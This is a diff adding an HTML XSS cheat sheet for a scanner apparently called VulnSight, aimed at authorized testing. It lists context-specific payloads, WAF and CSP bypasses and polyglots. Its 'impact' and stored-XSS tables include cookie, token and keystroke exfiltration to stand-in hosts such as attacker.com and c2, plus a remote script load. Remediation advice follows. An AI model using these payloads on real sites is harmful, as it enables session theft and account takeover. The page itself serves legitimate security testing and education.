@@ -1,0 +1,521 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>XSS Cheat Sheet — VulnSight</title>
+  <style>
+    :root {
+      --bg: #f3f5f8; --panel: #ffffff; --line: #e3e8ee;
+      --text: #152033; --muted: #5c6b7a; --subtle: #8a97a6;
+      --cyan: #155e8a; --blue: #1d6fa3;
+      --red: #c81e4a; --orange: #c85a12; --yellow: #b38600;
+      --green: #15803d; --purple: #6d28d9; --teal: #0d9488;
+    }
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: var(--bg); color: var(--text);
+      font-family: 'Segoe UI', system-ui, sans-serif;
+      font-size: 14px; line-height: 1.6;
+    }
+    .page { max-width: 1100px; margin: 0 auto; padding: 32px 20px 60px; }
+    header {
+      border-bottom: 1px solid var(--line);
+      padding-bottom: 20px; margin-bottom: 28px;
+    }
+    header h1 { font-size: 1.7rem; color: var(--teal); margin-bottom: 4px; }
+    header p  { color: var(--muted); font-size: .85rem; }
+    .warning {
+      background: #fff6eb; border: 1px solid #f0d3a8; border-left: 4px solid var(--orange);
+      border-radius: 8px; padding: 12px 16px; margin-bottom: 28px; color: #7a4a12;
+      font-size: .85rem;
+    }
+    .info-box {
+      background: #ecfdf5; border: 1px solid #a7f3d0; border-left: 4px solid var(--teal);
+      border-radius: 8px; padding: 12px 16px; margin-bottom: 28px; color: #065f46;
+      font-size: .85rem;
+    }
+    .grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(460px, 1fr)); gap: 20px; }
+    .card {
+      background: var(--panel); border: 1px solid var(--line);
+      border-radius: 12px; overflow: hidden;
+    }
+    .card-head {
+      padding: 12px 16px;
+      display: flex; align-items: center; gap: 10px;
+      border-bottom: 1px solid var(--line);
+    }
+    .card-head h2 { font-size: .92rem; font-weight: 600; }
+    .tag {
+      font-size: .65rem; font-weight: 700; text-transform: uppercase;
+      letter-spacing: .08em; padding: 2px 8px; border-radius: 20px;
+      color: #fff;
+    }
+    .tag-critical { background: var(--red); }
+    .tag-high   { background: var(--orange); }
+    .tag-medium { background: var(--yellow); color: #fff; }
+    .tag-low    { background: var(--cyan); }
+    .tag-bypass { background: var(--purple); }
+    .tag-teal   { background: var(--teal); }
+    .tag-info   { background: #6b7c8d; }
+    .card-body  { padding: 14px 16px; }
+    table { width: 100%; border-collapse: collapse; font-size: .82rem; }
+    th {
+      text-align: left; font-size: .7rem; font-weight: 600;
+      text-transform: uppercase; letter-spacing: .07em;
+      color: var(--muted); padding: 0 0 8px;
+    }
+    td { padding: 5px 8px 5px 0; vertical-align: top; border-top: 1px solid var(--line); }
+    td:first-child { width: 50%; }
+    code {
+      background: #f4f7fa; border: 1px solid var(--line);
+      border-radius: 4px; padding: 2px 7px;
+      font-family: 'Fira Code', 'Cascadia Code', monospace;
+      font-size: .8rem; color: var(--teal); word-break: break-all;
+    }
+    .note { color: var(--muted); font-size: .78rem; font-style: italic; }
+    .section-label {
+      font-size: .68rem; font-weight: 700; text-transform: uppercase;
+      letter-spacing: .12em; color: var(--subtle);
+      padding: 6px 0 4px; margin-top: 10px;
+    }
+    .full { grid-column: 1 / -1; }
+    .remediation-list { list-style: none; padding: 0; }
+    .remediation-list li {
+      padding: 7px 0;
+      border-top: 1px solid var(--line);
+      font-size: .85rem;
+    }
+    .remediation-list li:first-child { border-top: none; }
+    .remediation-list li::before { content: "✅ "; }
+    footer { margin-top: 32px; color: var(--subtle); font-size: .78rem; text-align: center; }
+    @media print {
+      body { background: #fff; color: #111; }
+      .card { border-color: #ccc; background: #f9f9f9; }
+      code { background: #f0f0f0; color: #0a6b60; border-color: #ccc; }
+      .warning { background: #fff9ec; }
+    }
+    @media (max-width: 540px) { .grid { grid-template-columns: 1fr; } }
+  </style>
+</head>
+<body>
+<div class="page">
+  <header>
+    <h1>🛡 XSS (Cross-Site Scripting) Cheat Sheet</h1>
+    <p>VulnSight reference · For authorized security assessment only · Manual validation required after any automated finding</p>
+  </header>
+
+  <div class="warning">
+    ⚠ <strong>Authorized use only.</strong> Send XSS payloads only to systems you own or have explicit written permission to test. Unauthorized testing is illegal.
+  </div>
+
+  <div class="info-box">
+    ℹ <strong>VulnSight uses safe canary payloads.</strong> The active XSS probe injects the string
+    <code>&lt;vulnsight-xss-canary&gt;</code> and checks whether it appears <em>unescaped</em> in the response.
+    No scripts execute during the probe. Use the payloads below only after confirming reflection during manual testing.
+  </div>
+
+  <div class="grid">
+
+    <!-- ── Context Overview ── -->
+    <div class="card full">
+      <div class="card-head">
+        <h2>XSS Context Map</h2>
+        <span class="tag tag-info">Reference</span>
+      </div>
+      <div class="card-body">
+        <table>
+          <thead><tr><th>Context</th><th>Example injection point</th><th>Payload pattern</th><th>Escape to watch for</th></tr></thead>
+          <tbody>
+            <tr>
+              <td>HTML body</td>
+              <td><code>&lt;p&gt;Hello, NAME&lt;/p&gt;</code></td>
+              <td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td>
+              <td><code>&amp;lt;</code> / <code>&amp;gt;</code> encoding</td>
+            </tr>
+            <tr>
+              <td>HTML attribute (double-quoted)</td>
+              <td><code>&lt;input value="NAME"&gt;</code></td>
+              <td><code>" onmouseover="alert(1)</code></td>
+              <td><code>&amp;quot;</code> encoding</td>
+            </tr>
+            <tr>
+              <td>HTML attribute (single-quoted)</td>
+              <td><code>&lt;a href='NAME'&gt;</code></td>
+              <td><code>' onmouseover='alert(1)</code></td>
+              <td><code>&amp;#x27;</code> encoding</td>
+            </tr>
+            <tr>
+              <td>URL / href attribute</td>
+              <td><code>&lt;a href="NAME"&gt;</code></td>
+              <td><code>javascript:alert(1)</code></td>
+              <td>Protocol validation, URL encoding</td>
+            </tr>
+            <tr>
+              <td>JavaScript string (single-quoted)</td>
+              <td><code>var x = 'NAME';</code></td>
+              <td><code>'-alert(1)-'</code></td>
+              <td><code>\'</code> escaping</td>
+            </tr>
+            <tr>
+              <td>JavaScript string (double-quoted)</td>
+              <td><code>var x = "NAME";</code></td>
+              <td><code>"-alert(1)-"</code></td>
+              <td><code>\"</code> escaping</td>
+            </tr>
+            <tr>
+              <td>Template literal / backtick</td>
+              <td><code>var x = `NAME`;</code></td>
+              <td><code>${alert(1)}</code></td>
+              <td>Backtick escaping, template literal awareness</td>
+            </tr>
+            <tr>
+              <td>JSON value in &lt;script&gt;</td>
+              <td><code>var data = {"k":"NAME"};</code></td>
+              <td><code>"}&lt;/script&gt;&lt;script&gt;alert(1)//</code></td>
+              <td>JSON encoding, closing-tag escaping</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── Reflected XSS ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>Reflected XSS — Basic Payloads</h2>
+        <span class="tag tag-critical">Critical</span>
+      </div>
+      <div class="card-body">
+        <div class="section-label">HTML body context</div>
+        <table>
+          <thead><tr><th>Payload</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>Classic; blocked by most CSPs</td></tr>
+            <tr><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td>No closing tag needed</td></tr>
+            <tr><td><code>&lt;svg onload=alert(1)&gt;</code></td><td>SVG context; works in HTML5</td></tr>
+            <tr><td><code>&lt;body onload=alert(1)&gt;</code></td><td>Body tag injection</td></tr>
+            <tr><td><code>&lt;details open ontoggle=alert(1)&gt;</code></td><td>No user interaction required</td></tr>
+            <tr><td><code>&lt;iframe src="javascript:alert(1)"&gt;</code></td><td>Protocol injection</td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">Attribute context (break out of attribute)</div>
+        <table>
+          <thead><tr><th>Payload</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>" onmouseover="alert(1)</code></td><td>Double-quote attr break</td></tr>
+            <tr><td><code>' onmouseover='alert(1)</code></td><td>Single-quote attr break</td></tr>
+            <tr><td><code>" autofocus onfocus="alert(1)</code></td><td>Focus-based, no click needed</td></tr>
+            <tr><td><code>"><img src=x onerror=alert(1)></code></td><td>Close tag + inject</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── DOM-based XSS ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>DOM-Based XSS — Sinks &amp; Sources</h2>
+        <span class="tag tag-critical">Critical</span>
+      </div>
+      <div class="card-body">
+        <div class="section-label">Common sources (attacker-controlled input)</div>
+        <table>
+          <thead><tr><th>Source</th><th>Example</th></tr></thead>
+          <tbody>
+            <tr><td><code>location.hash</code></td><td><code>example.com/page#&lt;img onerror=…&gt;</code></td></tr>
+            <tr><td><code>location.search</code></td><td><code>?q=&lt;script&gt;…&lt;/script&gt;</code></td></tr>
+            <tr><td><code>document.referrer</code></td><td>Injected via crafted referrer</td></tr>
+            <tr><td><code>postMessage</code></td><td>Cross-frame message events</td></tr>
+            <tr><td><code>localStorage / sessionStorage</code></td><td>Previously stored malicious data</td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">Dangerous sinks</div>
+        <table>
+          <thead><tr><th>Sink</th><th>Risk</th></tr></thead>
+          <tbody>
+            <tr><td><code>element.innerHTML = ...</code></td><td>Executes injected HTML/JS</td></tr>
+            <tr><td><code>document.write(...)</code></td><td>Directly writes to DOM</td></tr>
+            <tr><td><code>eval(...)</code></td><td>Executes arbitrary code</td></tr>
+            <tr><td><code>setTimeout('string')</code></td><td>Evaluates string as JS</td></tr>
+            <tr><td><code>new Function('string')</code></td><td>Dynamic function creation</td></tr>
+            <tr><td><code>element.outerHTML = ...</code></td><td>Replaces element with injected HTML</td></tr>
+            <tr><td><code>insertAdjacentHTML</code></td><td>Inserts HTML adjacent to element</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── Stored XSS ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>Stored XSS — Vectors</h2>
+        <span class="tag tag-critical">Critical</span>
+      </div>
+      <div class="card-body">
+        <p class="note" style="margin-bottom:12px">Stored XSS is injected via any server-side stored field (comment, profile, message, etc.) and executes when another user views the content.</p>
+        <div class="section-label">Common entry points</div>
+        <table>
+          <thead><tr><th>Input field</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td>Comment / message body</td><td>HTML not stripped or encoded</td></tr>
+            <tr><td>Username / display name</td><td>Reflected in page headers/nav</td></tr>
+            <tr><td>Profile fields (bio, URL)</td><td>href sink — try <code>javascript:</code></td></tr>
+            <tr><td>File upload filename</td><td>Rendered in file listings</td></tr>
+            <tr><td>HTTP header values</td><td>User-Agent, Referer logged to admin UI</td></tr>
+            <tr><td>JSON / API response fields</td><td>Rendered by client-side templates</td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">Payloads with persistence</div>
+        <table>
+          <thead><tr><th>Payload</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>&lt;img src=x onerror=fetch('https://c2/?c='+document.cookie)&gt;</code></td><td>Cookie exfiltration</td></tr>
+            <tr><td><code>&lt;svg/onload=eval(atob('BASE64'))&gt;</code></td><td>Obfuscated payload</td></tr>
+            <tr><td><code>&lt;script src="https://attacker.com/xss.js"&gt;&lt;/script&gt;</code></td><td>Remote script load</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── WAF / Filter Bypass ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>WAF &amp; Filter Bypass Techniques</h2>
+        <span class="tag tag-bypass">Bypass</span>
+      </div>
+      <div class="card-body">
+        <div class="section-label">Case / encoding</div>
+        <table>
+          <thead><tr><th>Technique</th><th>Example</th></tr></thead>
+          <tbody>
+            <tr><td>Mixed case</td><td><code>&lt;ScRiPt&gt;alert(1)&lt;/sCrIpT&gt;</code></td></tr>
+            <tr><td>HTML entity encode</td><td><code>&amp;#60;script&amp;#62;alert(1)&amp;#60;/script&amp;#62;</code></td></tr>
+            <tr><td>URL encode</td><td><code>%3Cscript%3Ealert(1)%3C%2Fscript%3E</code></td></tr>
+            <tr><td>Double URL encode</td><td><code>%253Cscript%253E</code></td></tr>
+            <tr><td>Unicode escape (JS)</td><td><code>\u003cscript\u003e</code></td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">Tag / attribute variation</div>
+        <table>
+          <thead><tr><th>Technique</th><th>Example</th></tr></thead>
+          <tbody>
+            <tr><td>No script tag</td><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td></tr>
+            <tr><td>No quotes</td><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td></tr>
+            <tr><td>Null bytes</td><td><code>&lt;scri\x00pt&gt;alert(1)&lt;/script&gt;</code></td></tr>
+            <tr><td>Whitespace variants</td><td><code>&lt;img/src=x onerror=alert(1)&gt;</code></td></tr>
+            <tr><td>Extra attributes</td><td><code>&lt;img STYLE="background:url(javascript:alert(1))"&gt;</code></td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">String obfuscation</div>
+        <table>
+          <thead><tr><th>Payload</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>alert`1`</code></td><td>Template literal — no parentheses</td></tr>
+            <tr><td><code>(alert)(1)</code></td><td>Parentheses around function name</td></tr>
+            <tr><td><code>window['alert'](1)</code></td><td>Bracket notation</td></tr>
+            <tr><td><code>eval('ale'+'rt(1)')</code></td><td>String concat in eval</td></tr>
+            <tr><td><code>&#97;&#108;&#101;&#114;&#116;(1)</code></td><td>HTML entity function name</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── CSP Bypass ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>Content-Security-Policy Bypass</h2>
+        <span class="tag tag-bypass">Bypass</span>
+      </div>
+      <div class="card-body">
+        <div class="section-label">Common weak CSP patterns</div>
+        <table>
+          <thead><tr><th>Weak policy</th><th>Bypass</th></tr></thead>
+          <tbody>
+            <tr><td><code>'unsafe-inline'</code> present</td><td>Inline event handlers and &lt;script&gt; tags work</td></tr>
+            <tr><td><code>'unsafe-eval'</code> present</td><td><code>eval()</code>, <code>setTimeout(str)</code> work</td></tr>
+            <tr><td>Wildcard <code>*</code> in script-src</td><td>Load from any external domain</td></tr>
+            <tr><td>Trusted CDN in allowlist</td><td>Inject via JSONP or angular.js from CDN</td></tr>
+            <tr><td>data: URI allowed</td><td><code>&lt;script src="data:,alert(1)"&gt;</code></td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">JSONP / Angular bypass pattern</div>
+        <table>
+          <thead><tr><th>Payload</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>&lt;script src="//cdn.jsdelivr.net/…/angular.js"&gt;&lt;/script&gt;</code></td><td>Loads Angular from allowed CDN</td></tr>
+            <tr><td><code>&lt;div ng-app&gt;{{constructor.constructor('alert(1)')()}}&lt;/div&gt;</code></td><td>Angular template injection</td></tr>
+            <tr><td><code>//api.example.com/json?callback=alert</code></td><td>JSONP callback — allowed origin, executes JS</td></tr>
+          </tbody>
+        </table>
+        <p class="note" style="margin-top:10px">The most effective CSP uses nonces or hashes, removes <code>'unsafe-inline'</code>/<code>'unsafe-eval'</code>, avoids wildcards, and uses <code>strict-dynamic</code>.</p>
+      </div>
+    </div>
+
+    <!-- ── JavaScript Sinks (DOM) ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>Exploiting DOM Sinks</h2>
+        <span class="tag tag-high">High</span>
+      </div>
+      <div class="card-body">
+        <div class="section-label">Exploiting innerHTML</div>
+        <table>
+          <thead><tr><th>Pattern</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>element.innerHTML = userInput</code></td><td>Inject: <code>&lt;img src=x onerror=alert(1)&gt;</code></td></tr>
+            <tr><td><code>document.write(location.search)</code></td><td>Inject: <code>?q=&lt;script&gt;alert(1)&lt;/script&gt;</code></td></tr>
+            <tr><td><code>el.insertAdjacentHTML('beforeend', data)</code></td><td>Same payload as innerHTML</td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">Exploiting eval / setTimeout</div>
+        <table>
+          <thead><tr><th>Pattern</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>eval(userInput)</code></td><td>Inject: <code>alert(1)</code> directly</td></tr>
+            <tr><td><code>setTimeout(userInput, 100)</code></td><td>Inject: <code>alert(1)</code> as string arg</td></tr>
+            <tr><td><code>new Function(userInput)()</code></td><td>Inject: <code>return alert(1)</code></td></tr>
+          </tbody>
+        </table>
+        <div class="section-label" style="margin-top:14px">Prototype pollution to XSS</div>
+        <table>
+          <thead><tr><th>Payload</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td><code>{"__proto__":{"innerHTML":"&lt;img onerror=alert(1) src=x&gt;"}}</code></td><td>Gadget-dependent</td></tr>
+            <tr><td><code>?__proto__[innerHTML]=&lt;img onerror=alert(1) src&gt;</code></td><td>Query string prototype pollution</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── Polyglot Payloads ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>XSS Polyglots</h2>
+        <span class="tag tag-bypass">Multi-context</span>
+      </div>
+      <div class="card-body">
+        <p class="note" style="margin-bottom:10px">Polyglots are payloads designed to work across multiple injection contexts simultaneously.</p>
+        <table>
+          <thead><tr><th>Polyglot</th><th>Contexts</th></tr></thead>
+          <tbody>
+            <tr>
+              <td><code>javascript:/*--&gt;&lt;/title&gt;&lt;/style&gt;&lt;/textarea&gt;&lt;/script&gt;&lt;/xmp&gt;&lt;svg/onload='+/"/+/onmouseover=1/+/[*/[]/+alert(1)//'&gt;</code></td>
+              <td>HTML, attr, script, URL, CSS</td>
+            </tr>
+            <tr>
+              <td><code>'"&gt;&lt;svg/onload=alert(1)&gt;</code></td>
+              <td>HTML body + quoted attribute</td>
+            </tr>
+            <tr>
+              <td><code>"&gt;&lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td>
+              <td>Script block + HTML break</td>
+            </tr>
+            <tr>
+              <td><code>--!&gt;&lt;svg onload=alert(1)&gt;</code></td>
+              <td>HTML comment escape</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── Impact & Payloads ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>Impact Demonstration Payloads</h2>
+        <span class="tag tag-critical">Critical</span>
+      </div>
+      <div class="card-body">
+        <p class="note" style="margin-bottom:10px">Use only in authorized test environments. These demonstrate real-world impact.</p>
+        <table>
+          <thead><tr><th>Goal</th><th>Payload</th></tr></thead>
+          <tbody>
+            <tr><td>Cookie theft</td><td><code>&lt;img src=x onerror="fetch('https://attacker.com/?c='+encodeURIComponent(document.cookie))"&gt;</code></td></tr>
+            <tr><td>Session token exfil</td><td><code>&lt;svg onload="new Image().src='//c2/?x='+localStorage.getItem('token')"&gt;</code></td></tr>
+            <tr><td>Keylogger</td><td><code>&lt;svg onload="document.onkeypress=function(e){new Image().src='//c2/?k='+e.key}"&gt;</code></td></tr>
+            <tr><td>Page defacement</td><td><code>&lt;svg onload="document.body.innerHTML='Hacked'"&gt;</code></td></tr>
+            <tr><td>CSRf via XSS</td><td><code>&lt;svg onload="fetch('/api/change-email',{method:'POST',body:'email=attacker@evil.com',headers:{'Content-Type':'application/x-www-form-urlencoded'}})"&gt;</code></td></tr>
+            <tr><td>DOM clobbering</td><td><code>&lt;a id="x"&gt;&lt;a id="x" name="y" href="javascript:alert(1)"&gt;</code></td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── Remediation ── -->
+    <div class="card full">
+      <div class="card-head">
+        <h2>Remediation Guidance</h2>
+        <span class="tag tag-teal">Fix</span>
+      </div>
+      <div class="card-body">
+        <ul class="remediation-list">
+          <li><strong>Context-aware output encoding</strong> — HTML-encode in HTML context (<code>&amp;lt; &amp;gt; &amp;amp; &amp;quot; &amp;#x27;</code>), JavaScript-encode in script context, URL-encode in URL context. Never rely on a single generic encode.</li>
+          <li><strong>Use safe DOM APIs</strong> — Prefer <code>textContent</code> / <code>innerText</code> over <code>innerHTML</code>. Use <code>createElement</code> + <code>setAttribute</code> instead of building HTML strings.</li>
+          <li><strong>Avoid dangerous sinks</strong> — Eliminate <code>eval()</code>, <code>document.write()</code>, <code>setTimeout(string)</code>, <code>new Function()</code> with user-controlled input. Use <code>JSON.parse()</code> instead of <code>eval()</code>.</li>
+          <li><strong>Implement Content-Security-Policy</strong> — Use <code>script-src 'nonce-RANDOM'</code> or <code>script-src 'sha256-HASH'</code>. Remove <code>'unsafe-inline'</code> and <code>'unsafe-eval'</code>. Add <code>strict-dynamic</code>. Test with CSP Evaluator.</li>
+          <li><strong>Validate and sanitize input</strong> — Reject or strip unexpected characters server-side. Use a proven allowlist sanitizer (e.g. DOMPurify for HTML) — never write your own regex sanitizer.</li>
+          <li><strong>Use HttpOnly cookies</strong> — Setting <code>HttpOnly</code> prevents JavaScript from reading session cookies even if XSS fires, limiting session hijacking impact.</li>
+          <li><strong>Set X-Content-Type-Options: nosniff</strong> — Prevents MIME-type sniffing which can lead to XSS via uploaded files.</li>
+          <li><strong>Avoid <code>javascript:</code> URIs</strong> — Validate every URL value and reject any that begins with <code>javascript:</code>, <code>data:</code>, or <code>vbscript:</code>.</li>
+          <li><strong>Use framework-provided templating</strong> — React JSX, Angular interpolation, Vue templates, and Jinja2 auto-escape HTML by default. Disable auto-escaping (<code>dangerouslySetInnerHTML</code>, <code>|safe</code>) only with fully sanitized data.</li>
+          <li><strong>Subresource Integrity (SRI)</strong> — Add <code>integrity</code> attributes to <code>&lt;script&gt;</code> and <code>&lt;link&gt;</code> tags that load external resources to prevent CDN compromise attacks.</li>
+        </ul>
+      </div>
+    </div>
+
+    <!-- ── Testing Tools ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>Testing &amp; Tooling References</h2>
+        <span class="tag tag-info">Tools</span>
+      </div>
+      <div class="card-body">
+        <table>
+          <thead><tr><th>Tool / Resource</th><th>Use</th></tr></thead>
+          <tbody>
+            <tr><td><strong>Burp Suite</strong></td><td>Intercept, replay, fuzz parameters; active scan</td></tr>
+            <tr><td><strong>OWASP ZAP</strong></td><td>Open-source proxy with XSS scanner</td></tr>
+            <tr><td><strong>DOMPurify</strong></td><td>Client-side HTML sanitizer — use for safe innerHTML</td></tr>
+            <tr><td><strong>CSP Evaluator</strong> (csp-evaluator.withgoogle.com)</td><td>Check CSP strength</td></tr>
+            <tr><td><strong>XSS Hunter</strong></td><td>Out-of-band / blind XSS detection callbacks</td></tr>
+            <tr><td><strong>OWASP XSS Cheat Sheet</strong></td><td>Comprehensive context-specific guidance</td></tr>
+            <tr><td><strong>PortSwigger Web Security Academy</strong></td><td>Free interactive XSS labs</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- ── VulnSight Canary Info ── -->
+    <div class="card">
+      <div class="card-head">
+        <h2>VulnSight XSS Probe — How It Works</h2>
+        <span class="tag tag-teal">VulnSight</span>
+      </div>
+      <div class="card-body">
+        <table>
+          <thead><tr><th>Status</th><th>Meaning</th></tr></thead>
+          <tbody>
+            <tr><td><strong style="color:#c81e4a">🔴 Reflected (Unescaped)</strong></td><td>Canary appears verbatim — potential XSS; test manually with real payloads</td></tr>
+            <tr><td><strong style="color:#15803d">🟢 Reflected (Encoded)</strong></td><td>Canary present but HTML-encoded — application appears to sanitize correctly</td></tr>
+            <tr><td><strong>⚪ No reflection</strong></td><td>Canary not found in response — not reflected here (may be reflected elsewhere)</td></tr>
+            <tr><td><strong>🔵 Skipped</strong></td><td>POST form field — use a proxy for POST body testing</td></tr>
+            <tr><td><strong>⬜ Not selected</strong></td><td>Param was not checked for probing in this run</td></tr>
+          </tbody>
+        </table>
+        <p class="note" style="margin-top:12px">
+          The canary payload <code>&lt;vulnsight-xss-canary&gt;</code> is a custom HTML tag with no executable content.
+          No scripts are injected; no events fire; no data is sent to external servers during the probe.
+          A "reflected" result is a strong indicator, not proof — confirm manually with executable payloads in a controlled environment.
+        </p>
+      </div>
+    </div>
+
+  </div><!-- .grid -->
+
+  <footer>
+    VulnSight XSS Cheat Sheet · Authorized use only · Cross-site scripting findings require manual validation · Not a complete penetration test
+  </footer>
+</div>
+</body>
+</html>
